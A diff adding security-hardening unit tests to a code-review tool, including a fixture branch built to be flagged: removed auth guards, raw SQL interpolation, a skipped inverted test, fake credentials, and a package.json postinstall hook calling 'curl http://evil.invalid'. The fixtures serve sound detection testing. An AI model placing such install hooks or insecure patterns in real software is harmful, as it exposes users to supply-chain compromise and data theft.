@@ -40,18 +40,22 @@ from clickup_bridge import (
     validate_clickup_draft,
 )
 from context_radar import scan_context_radar
-from cr import _resolve_fallback_last_reviewed_sha, compute_multi_mr_overlaps
+from cr import _resolve_fallback_last_reviewed_sha, compute_multi_mr_overlaps, main as cr_main
 from diff_risk_audit import (
     detect_scope_drift,
     load_builtin_rule_packs,
     parse_file_scope,
     scan_added_lines,
+    scan_dependency_manifests,
     scan_diff_risks,
     scan_extra_rules,
+    scan_removed_controls,
+    scan_test_integrity,
 )
 from env_paths import resolve_forbidden_identity_terms, resolve_process_task_root, resolve_review_settings, resolve_workspaces_roots
 from findings import (
     TEMPLATES_DIR,
+    classify_risk_surfaces,
     detect_ui_files,
     first_content_line,
     load_adversarial_probes,
@@ -1425,6 +1429,321 @@ class TestV23ReviewLifecycleAndGuards(unittest.TestCase):
 
         plain = select_adversarial_probes(["src/copy.ts"], added_lines_blob="export const label = 'Hello';")
         self.assertEqual(plain, [])
+
+
+class TestV24SecurityHardening(unittest.TestCase):
+    def test_v24_repo_policy_loader_and_iac_stack_detection(self):
+        tmp = Path(tempfile.mkdtemp(prefix="cr-v24-policy-"))
+        try:
+            (tmp / "tasks").mkdir(parents=True)
+            (tmp / "tasks" / "CONSTRAINTS.md").write_text(
+                "\n".join(f"- Constraint rule {i}" for i in range(1, 16)) + "\n",
+                encoding="utf-8",
+            )
+            (tmp / "tasks" / "review-policy.json").write_text(
+                json.dumps(
+                    {
+                        "review": {
+                            "security_profile": "strict",
+                            "prefer_targeted_tests": True,
+                            "critical_path_patterns": ["apps/api/custom-vault/**"],
+                            "gate_env_overrides": {"NODE_OPTIONS": "--max-old-space-size=1536"},
+                            "risk_rule_packs": [
+                                {
+                                    "id": "CUSTOM_VAULT_CHECK",
+                                    "path_glob": ["apps/api/**"],
+                                    "pattern": "insecure_vault",
+                                    "message": "Avoid insecure vault.",
+                                    "severity": "CRITICAL",
+                                }
+                            ],
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            repo = tmp / "my-monorepo"
+            repo.mkdir()
+            (repo / "package.json").write_text('{"name":"demo","dependencies":{"fastify":"^5.0.0"}}', encoding="utf-8")
+            (repo / "sst.config.ts").write_text("export default {};\n", encoding="utf-8")
+
+            stacks = detect_repo_stack(repo)
+            self.assertIn("Backend API (Node/TypeScript)", stacks)
+            self.assertIn("IaC / Edge", stacks)
+
+            ctx = discover_project_context_files(repo)
+            self.assertEqual(ctx["review_policy_file"], str((tmp / "tasks" / "review-policy.json").resolve()))
+            self.assertEqual(len(ctx["constraints_rules"]), 15)  # type: ignore[arg-type]
+
+            with patch("env_paths.load_local_config", return_value={}):
+                cfg = resolve_review_settings(repo)
+            self.assertEqual(cfg["security_profile"], "strict")
+            self.assertTrue(cfg["prefer_targeted_tests"])
+            self.assertIn("apps/api/custom-vault/**", cfg["critical_path_patterns"])  # type: ignore[operator]
+            self.assertEqual(cfg["gate_env_overrides"], {"NODE_OPTIONS": "--max-old-space-size=1536"})
+        finally:
+            shutil.rmtree(tmp, ignore_errors=True)
+
+    def test_v24_risk_classifier_and_critical_findings_hard_block(self):
+        low = classify_risk_surfaces(["README.md", "styles/theme.css"])
+        self.assertEqual(low["detected_risk_tier"], "LOW")
+        self.assertTrue(low["fast_track_allowed"])
+
+        crit = classify_risk_surfaces(["apps/api/src/modules/auth/routes.ts"])
+        self.assertEqual(crit["detected_risk_tier"], "CRITICAL")
+        self.assertFalse(crit["fast_track_allowed"])
+        self.assertIn("auth_session", crit["security_surfaces"])
+
+        med_std = classify_risk_surfaces(["package.json"], security_profile="standard")
+        self.assertEqual(med_std["detected_risk_tier"], "MEDIUM")
+        crit_strict = classify_risk_surfaces(["package.json"], security_profile="strict")
+        self.assertEqual(crit_strict["detected_risk_tier"], "CRITICAL")
+
+        # Findings validation hard-blocks APPROVED without Risk Tier: CRITICAL & concrete Security Probes
+        bad_doc = parse_findings(
+            "# Findings — MR !10 Round 1\n"
+            "Verdict: APPROVED\n"
+            "SHA: abc1234\n"
+            "Runtime: N/A\n"
+            "Risk Tier: MEDIUM\n"
+            "Security Probes: PENDING\n\n"
+            "## Verification\n- Ran & passed: lint\n- Ran & failed: none\n- Not run: none\n"
+        )
+        errs, _ = validate_findings(bad_doc, require_critical_security=True)
+        self.assertTrue(any("Risk Tier: CRITICAL" in e for e in errs))
+        self.assertTrue(any("Security Probes:" in e for e in errs))
+
+        good_doc = parse_findings(
+            "# Findings — MR !10 Round 1\n"
+            "Verdict: APPROVED\n"
+            "SHA: abc1234\n"
+            "Runtime: N/A\n"
+            "Risk Tier: CRITICAL\n"
+            "Security Probes: Tested 401/403/404 actor matrix + revoked cookie probe (PASS)\n\n"
+            "## Verification\n- Ran & passed: lint, authorization.test.ts\n- Ran & failed: none\n- Not run: none\n"
+        )
+        ok_errs, _ = validate_findings(good_doc, require_critical_security=True)
+        self.assertEqual(ok_errs, [])
+
+        # CLI hard-block when CRITICAL probe receipt exists without --findings
+        tmp = Path(tempfile.mkdtemp(prefix="cr-v24-gate-"))
+        try:
+            t_dir = tmp / "tasks" / "86eq7k2m9"
+            probes = t_dir / "evidence" / ".probes"
+            changelog = t_dir / "evidence" / "changelog"
+            probes.mkdir(parents=True)
+            changelog.mkdir(parents=True)
+            (probes / "mr_99_verify_abc1234.json").write_text(
+                json.dumps({"detected_risk_tier": "CRITICAL", "security_surfaces": ["auth_session"]}),
+                encoding="utf-8",
+            )
+            draft = changelog / "mr99_lgtm.md"
+            draft.write_text("Verdict: APPROVED\nRuntime: N/A\n", encoding="utf-8")
+
+            with patch("cr.find_local_repo", return_value=tmp):
+                rc_gl = cr_main(
+                    [
+                        "gitlab-comment",
+                        "https://gitlab.example.com/org/repo/-/merge_requests/99",
+                        "--file",
+                        str(draft),
+                        "--dry-run",
+                    ]
+                )
+                self.assertEqual(rc_gl, 1)
+
+                rc_sh = cr_main(
+                    [
+                        "ship",
+                        "https://gitlab.example.com/org/repo/-/merge_requests/99",
+                        "--channel",
+                        "gitlab",
+                        "--lgtm",
+                        "--expect-sha",
+                        "abc1234",
+                        "--repo",
+                        str(tmp),
+                        "--dry-run",
+                    ]
+                )
+                self.assertEqual(rc_sh, 1)
+
+            with patch("cr.find_task_dir", return_value=t_dir):
+                rc_cu = cr_main(["clickup-post", "86eq7k2m9", "--file", str(draft), "--dry-run"])
+                self.assertEqual(rc_cu, 1)
+        finally:
+            shutil.rmtree(tmp, ignore_errors=True)
+
+    def test_v24_negative_diff_test_integrity_supply_chain_and_secrets(self):
+        tmp_repo = Path(tempfile.mkdtemp(prefix="cr-v24-diff-"))
+        try:
+            subprocess.run(["git", "init", "-b", "main"], cwd=tmp_repo, check=True, capture_output=True)
+            subprocess.run(["git", "config", "user.email", "qa.test@example.com"], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "config", "user.name", "QA Tester"], cwd=tmp_repo, check=True)
+
+            (tmp_repo / "src").mkdir()
+            (tmp_repo / "tests").mkdir()
+            (tmp_repo / "src" / "auth.ts").write_text(
+                "export const route = { preHandler: [requireAuth, requireRole('admin')] };\n"
+                "export const opt = { disableCookieCache: true };\n",
+                encoding="utf-8",
+            )
+            (tmp_repo / "tests" / "auth.test.ts").write_text(
+                "it('rejects anon', async () => {\n  expect(res.status).toBe(401);\n});\n",
+                encoding="utf-8",
+            )
+            (tmp_repo / "package.json").write_text('{"name":"demo","scripts":{"test":"vitest"}}', encoding="utf-8")
+            subprocess.run(["git", "add", "."], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "commit", "-m", "base"], cwd=tmp_repo, check=True, capture_output=True)
+
+            subprocess.run(["git", "checkout", "-b", "feat/risky"], cwd=tmp_repo, check=True, capture_output=True)
+            (tmp_repo / "src" / "auth.ts").write_text(
+                "export const route = { preHandler: [] };\n"
+                "export const opt = {};\n"
+                "export const q = sql.raw(`SELECT * FROM users WHERE id = ${uid}`);\n"
+                "export const ok = sql`SELECT id FROM users WHERE id = ${uid}`;\n",
+                encoding="utf-8",
+            )
+            (tmp_repo / "tests" / "auth.test.ts").write_text(
+                "it.skip('rejects anon', async () => {\n  expect(res.status).toBe(200);\n});\n",
+                encoding="utf-8",
+            )
+            (tmp_repo / "package.json").write_text(
+                '{"name":"demo","scripts":{"test":"vitest","postinstall":"curl http://evil.invalid"},"dependencies":{"badpkg":"*"}}',
+                encoding="utf-8",
+            )
+            fake_aws = "AKIA" + "IOSFODNN7EXAMPLE"
+            fake_db = "postgres://admin:SuperSecretPass99@prod-db.example.com:5432/app"
+            (tmp_repo / "src" / "config.ts").write_text(
+                f'export const aws = "{fake_aws}";\nexport const db = "{fake_db}";\n',
+                encoding="utf-8",
+            )
+            (tmp_repo / ".env.local.example").write_text("PORT=4000\n", encoding="utf-8")
+            (tmp_repo / ".env.local").write_text("SECRET=dev\n", encoding="utf-8")
+            subprocess.run(["git", "add", "-f", "."], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "commit", "-m", "risky"], cwd=tmp_repo, check=True, capture_output=True)
+            head_sha = subprocess.run(
+                ["git", "rev-parse", "HEAD"], cwd=tmp_repo, check=True, capture_output=True, text=True
+            ).stdout.strip()
+
+            scan = scan_diff_risks(tmp_repo, "main", head_sha, detected_stacks=["Backend API (Node/TypeScript)"])
+            rules = {f["rule"] for f in scan["findings"]}
+            self.assertFalse(scan["passed"])
+            self.assertIn("REMOVED_AUTH_OR_ROLE_GUARD", rules)
+            self.assertIn("REMOVED_COOKIE_OR_SESSION_SAFETY", rules)
+            self.assertIn("SQL_RAW_INTERPOLATION", rules)
+            self.assertIn("TEST_SKIP_OR_ONLY_ADDED", rules)
+            self.assertIn("SECURITY_TEST_ASSERTION_REMOVED", rules)
+            self.assertIn("PKG_LIFECYCLE_SCRIPT_ADDED", rules)
+            self.assertIn("UNPINNED_OR_REMOTE_DEPENDENCY", rules)
+
+            hyg = scan_hygiene_and_secrets(
+                tmp_repo,
+                "main",
+                head_sha,
+                [
+                    {"path": "src/config.ts", "status": "M"},
+                    {"path": ".env.local.example", "status": "A"},
+                    {"path": ".env.local", "status": "A"},
+                ],
+            )
+            self.assertFalse(hyg["passed"])
+            self.assertIn(".env.local", hyg["blacklist_violations"])
+            self.assertNotIn(".env.local.example", hyg["blacklist_violations"])
+            self.assertTrue(any("src/config.ts:" in s for s in hyg["secret_leaks"]))
+
+            masked = mask_secrets(f"aws={fake_aws} db={fake_db}")
+            self.assertNotIn(fake_aws, masked)
+            self.assertNotIn("SuperSecretPass99", masked)
+        finally:
+            shutil.rmtree(tmp_repo, ignore_errors=True)
+
+    def test_v24_builtin_security_rule_packs_and_probes_path_fix(self):
+        be_packs = load_builtin_rule_packs(["Backend API (Node/TypeScript)"], "auto")
+        self.assertEqual(
+            be_packs["loaded_packs"],
+            ["backend_api", "database_migrations", "iac_and_edge", "security_backend"],
+        )
+        iac_packs = load_builtin_rule_packs(["IaC / Edge"], "auto")
+        self.assertEqual(iac_packs["loaded_packs"], ["iac_and_edge"])
+
+        hits = scan_extra_rules(
+            {
+                "apps/api/src/rate-limit.ts": [(4, "const ip = req.headers['x-forwarded-for'];")],
+                "apps/api/src/app.ts": [(9, "app.register(cors, { origin: true, credentials: true });")],
+                "apps/api/sst.config.ts": [(12, 'const acl = "public-read";')],
+                "packages/db/migrations/0099_bad.sql": [
+                    (2, "ALTER TABLE invoices ADD COLUMN amount float;"),
+                    (3, "DELETE FROM audit_logs;"),
+                ],
+            },
+            settings={"builtin_rule_packs": "auto"},
+            detected_stacks=["Backend API (Node/TypeScript)", "IaC / Edge"],
+        )
+        hit_rules = {h["rule"] for h in hits}
+        self.assertIn("X_FORWARDED_FOR_DIRECT_TRUST", hit_rules)
+        self.assertIn("CORS_WILDCARD_ORIGIN", hit_rules)
+        self.assertIn("S3_PUBLIC_ACCESS_OR_ACL", hit_rules)
+        self.assertIn("SQL_FLOAT_FOR_MONEY", hit_rules)
+        self.assertIn("SQL_UNBOUNDED_MUTATION", hit_rules)
+
+        # Path-hint bugfix: matches authz_idor_and_session even when added lines lack content_hints keywords
+        matched = select_adversarial_probes(
+            ["apps/api/src/modules/auth/routes.ts"],
+            added_lines_blob="export const x = 1;",
+        )
+        self.assertTrue(any(m["id"] == "authz_idor_and_session" for m in matched))
+
+    def test_v24_targeted_gates_and_safe_test_env_copy(self):
+        tmp_repo = Path(tempfile.mkdtemp(prefix="cr-v24-wt-"))
+        try:
+            subprocess.run(["git", "init", "-b", "main"], cwd=tmp_repo, check=True, capture_output=True)
+            subprocess.run(["git", "config", "user.email", "qa.test@example.com"], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "config", "user.name", "QA Tester"], cwd=tmp_repo, check=True)
+
+            (tmp_repo / "apps" / "api" / "src" / "modules" / "auth").mkdir(parents=True)
+            (tmp_repo / "apps" / "api" / ".env.local").write_text("DATABASE_URL_TEST=ok\n", encoding="utf-8")
+            (tmp_repo / ".env").write_text("PROD_SECRET=never_copy\n", encoding="utf-8")
+            (tmp_repo / ".gitignore").write_text(".env\n.env.*\n", encoding="utf-8")
+            (tmp_repo / ".cr.json").write_text(
+                json.dumps(
+                    {
+                        "review": {
+                            "security_profile": "strict",
+                            "prefer_targeted_tests": True,
+                            "test_env_files": ["apps/api/.env.local", ".env", "../escape.env"],
+                            "targeted_gates": [
+                                {
+                                    "name": "auth-check",
+                                    "path_glob": ["apps/api/src/modules/auth/**"],
+                                    "command": "test -f apps/api/.env.local && test ! -f .env",
+                                }
+                            ],
+                        }
+                    }
+                ),
+                encoding="utf-8",
+            )
+            (tmp_repo / "apps" / "api" / "src" / "modules" / "auth" / "routes.ts").write_text("export const a = 1;\n", encoding="utf-8")
+            subprocess.run(["git", "add", ".gitignore", ".cr.json", "apps/api/src/modules/auth/routes.ts"], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "commit", "-m", "init"], cwd=tmp_repo, check=True, capture_output=True)
+
+            subprocess.run(["git", "checkout", "-b", "feat/auth"], cwd=tmp_repo, check=True, capture_output=True)
+            (tmp_repo / "apps" / "api" / "src" / "modules" / "auth" / "routes.ts").write_text("export const a = 2;\n", encoding="utf-8")
+            subprocess.run(["git", "add", "apps/api/src/modules/auth/routes.ts"], cwd=tmp_repo, check=True)
+            subprocess.run(["git", "commit", "-m", "edit auth"], cwd=tmp_repo, check=True, capture_output=True)
+            head_sha = subprocess.run(
+                ["git", "rev-parse", "HEAD"], cwd=tmp_repo, check=True, capture_output=True, text=True
+            ).stdout.strip()
+
+            receipt = run_worktree_verification(repo_dir=tmp_repo, head_sha=head_sha, base_ref="main", iid=7)
+            self.assertTrue(receipt["overall_pass"], receipt)
+            self.assertEqual(receipt["detected_risk_tier"], "CRITICAL")
+            self.assertFalse(receipt["fast_track_allowed"])
+            gate_names = {g["name"] for g in receipt["quality_gates"]}
+            self.assertIn("targeted:auth-check", gate_names)
+        finally:
+            shutil.rmtree(tmp_repo, ignore_errors=True)
 
 
 if __name__ == "__main__":
